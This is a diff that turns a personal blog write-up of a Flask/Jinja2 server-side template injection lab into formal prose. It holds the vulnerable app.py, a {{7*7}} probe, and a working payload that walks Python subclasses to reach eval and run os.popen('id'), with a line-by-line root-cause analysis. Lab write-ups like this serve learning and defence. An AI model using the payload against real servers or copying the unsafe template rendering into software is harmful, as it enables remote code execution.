@@ -6,13 +6,12 @@ category: CVE
 draft: false
 ---
 
-# Description
-Flask is a popular Python web framework that uses Jinja2 as its template engine. A Server-Side Template Injection (SSTI) vulnerability can occur when user input is directly rendered in Jinja2 templates without proper sanitization, potentially leading to remote code execution.
+# Overview
+Flask is a Python web framework that uses Jinja2 as its template engine. Server-side template injection (SSTI) can occur when an application treats user input as part of the template source. In some cases, this can lead to remote code execution.
 
-> SSTI caused by Jinja2
+> Server-side template injection in a Flask application using Jinja2
 
-**SSTI**: When user input values ​​are inserted into an existing template.
-Perform arbitrary actions by inserting malicious payload using these syntax.
+**SSTI** occurs when the template engine interprets user-supplied syntax as instructions rather than data.
 
 This study uses Flask because its compact implementation makes the path from template injection to code execution comparatively easy to trace. The objective is to connect the proof of concept to the underlying object traversal rather than stopping at payload execution.
 
@@ -34,9 +33,9 @@ services:
 docker compose up -d
 ```
 
-Afterwards, when you visit `http://your-ip:8000/`, you will see the default page.
+The application served its default page at `http://your-ip:8000/`.
 
-If we look at one given file, `app.py`:
+The following listing shows the supplied `app.py` file:
 ```python
 from flask import Flask, request
 from jinja2 import Template
@@ -53,31 +52,20 @@ def index():
 if __name__ == "__main__":
     app.run()
 ```
-You can see the contents above.
-
-Take the value of `name` among `args` that is included in `url`.
-It seems to be rendered as is in the template.
-
-The default is `guest`.
+The handler reads `name` from the request’s `args` and incorporates the value directly into the template source before rendering it. If the parameter is absent, the handler uses `guest`.
 
 ---
-# Exploit
-All you have to do is know the grammar used in the template and apply it to perform malicious actions.
-Ah, I should write this quickly and go see the magic circle,...
-
-What was that, a year and a half ago? I remember `GPT` telling me to include {{7 * 7}} << when testing **SSTI**.
-
-So I am going to use that one.
+# Reproduction Results
+The initial test examined whether the template engine evaluated an arithmetic expression. I recalled a suggestion from `GPT` roughly a year and a half earlier to use {{7 * 7}} when testing for **SSTI**.
 ```
 http://your-ip:8000/?name={{7*7}}
 ```
 
-Once you enter, you can see that the calculation results are reflected!
+The rendered page displayed the result of the calculation.
 
-<a href="https://imgbb.com/"><img src="https://i.ibb.co/sdB3JhFx/2026-04-28-191916.png" alt="screenshot 2026 04 28 191916" border="0"></a>
+<a href="https://imgbb.com/"><img src="https://i.ibb.co/sdB3JhFx/2026-04-28-191916.png" alt="Rendered result of the arithmetic expression" border="0"></a>
 
-Therefore, run Python code using the `eval()` function as follows:
-`PoC` code can be written
+The following `PoC` illustrates the evaluation of Python code through `eval()`:
 
 ```python
 {% for c in [].__class__.__base__.__subclasses__() %}
@@ -92,57 +80,35 @@ Therefore, run Python code using the `eval()` function as follows:
 {% endif %}
 {% endfor %}
 ```
-If you just put this into `url` (with the value of `name`)
+The next screenshot shows the response when the template was supplied as the `name` parameter in the URL.
 
-<a href="https://ibb.co/pBHbNh06"><img src="https://i.ibb.co/KptbBK0c/2026-04-28-192159.png" alt="2026-04-28-192159" border="0"></a>
-This confirms the expected behavior.
+<a href="https://ibb.co/pBHbNh06"><img src="https://i.ibb.co/KptbBK0c/2026-04-28-192159.png" alt="Flask response to the template injection test" border="0"></a>
+The response matched the expected result.
 
 ---
 # Root-Cause Analysis
-I was a bit curious about this.
-Why are you calling `PoC` like that?
-No matter how much you follow the template engine syntax, isn't this a bit unexpected?
-that is right, I still do not want to see the % end, what about %
+The nested template directives and Python expressions initially made the `PoC` difficult to follow. I found the compact notation particularly challenging, so I examined each expression separately.
 
-The mixing of Python syntax within {} seems very strange.
-Okay, It remains unclear where it ends.
-
-In fact, is it because I have bad memories of short coding that my aversion to it has gotten a bit worse?
-
-no. I just did not want to interpret it, so I was forcing it. hmm,
-I'll keep going
-
-The reason is that `os.system()` cannot be called directly.
-However, the fact is that it is possible to enter by detour.
+The example accesses Python functionality indirectly because `os.system()` is not directly available in this template context.
 
 ---
 ```python
 {% for c in [].__class__.__base__.__subclasses__() %}
 ```
-If you take an empty list and find its class, you get `list`.
-`base` of `list` is the parent class `object`,
-`subclasses` returns a subclass.
-
-In other words, it is a collection of everything under `object` in Python~ something like this.
+An empty list belongs to the `list` class. Its base class is `object`. The `subclasses` operation returns the direct subclasses of `object`.
 
 ```python
 {% if c.__name__ == 'catch_warnings' %}
 ```
-By traversing as above, we find cases where the name is `catch_warnings`.
-To be precise, we are after a class with that name.
-
-Why? There appear are still a lot of objects left, narrowing them down already is not enough, and there are still more left to see the useful ones.
-
-But it feels a bit like a convention... I need to study it separately;;
+The condition selects the class named `catch_warnings` from the collection. Why this particular class is commonly selected warrants further study.
 
 ---
 ```python
 {% for b in c.__init__.__globals__.values() %}
 ```
-Take `catch_warnings.__init__` and extract the values ​​from `globals`.
-`__globals__` friend is an attribute and a dictionary containing the global namespace of the module in which a function is defined.
+The loop examines the values in the global namespace associated with `catch_warnings.__init__`. A function’s `__globals__` attribute is a dictionary representing the global namespace of the module in which the function was defined.
 
-ex)
+The following example illustrates the attribute:
 ```python
 base_value = 100  # global variable
 
@@ -157,35 +123,21 @@ print(my_func.__globals__['base_value'])
 ```python
 {% if b.__class__ == {}.__class__ %}
 ```
-He just checks to see if it matches the class of the dictionary, and does not care if it is a dictionary.
+The condition compares the class of the current value with the class of an empty dictionary.
 
 ```python
 {% if 'eval' in b.keys() %}
 ```
-Find the key `eval` in the filtered dictionary
-It seems like an attempt to find a dictionary of built-in functions.
+The next condition checks for the `eval` key. Its apparent purpose is to identify a dictionary of built-in functions.
 
 ```python
 {{ b['eval']('__import__("os").popen("id").read()') }}
 ```
-b['eval'] is jinja2, and its contents are set to `python`.
-Its role is to render execution results,
-Python scripts are used indirectly.
-
-As mentioned before, if you do not use indirect expressions, you will be kicked out of the sandbox.
-Inevitably builtin grammar..? What do they say about this? Anyway, only the internal function friends use it well.
-Bring it as if you are turning it upside down.
+The expression `b['eval']` appears in the Jinja2 template, while its string argument contains Python code. The template renders the result of that evaluation. The example thus relies on indirect access to built-in functionality rather than a direct call from the template. My original notes attributed this restriction to sandboxing.
 
 ---
-# Reviews
+# Reflections
 
-Ugh... it is hard to do 5 things a day. Even tomorrow is the middle day.
-I am not good at studying, and I am not even the type of person who works hard.
-I infer that talking about exams falls under opinions 1 and 2.
-
-Still, unwanted tests are sometimes quite painful.
-Slurp..
-
-I will write the rest well as well.
+Completing five case studies in one day proved challenging, particularly with a midterm exam scheduled for the following day. The workload prompted me to reconsider my study habits. I intend to give the remaining articles the attention they require.
 
 Additional Dreamhack case studies will be documented separately.
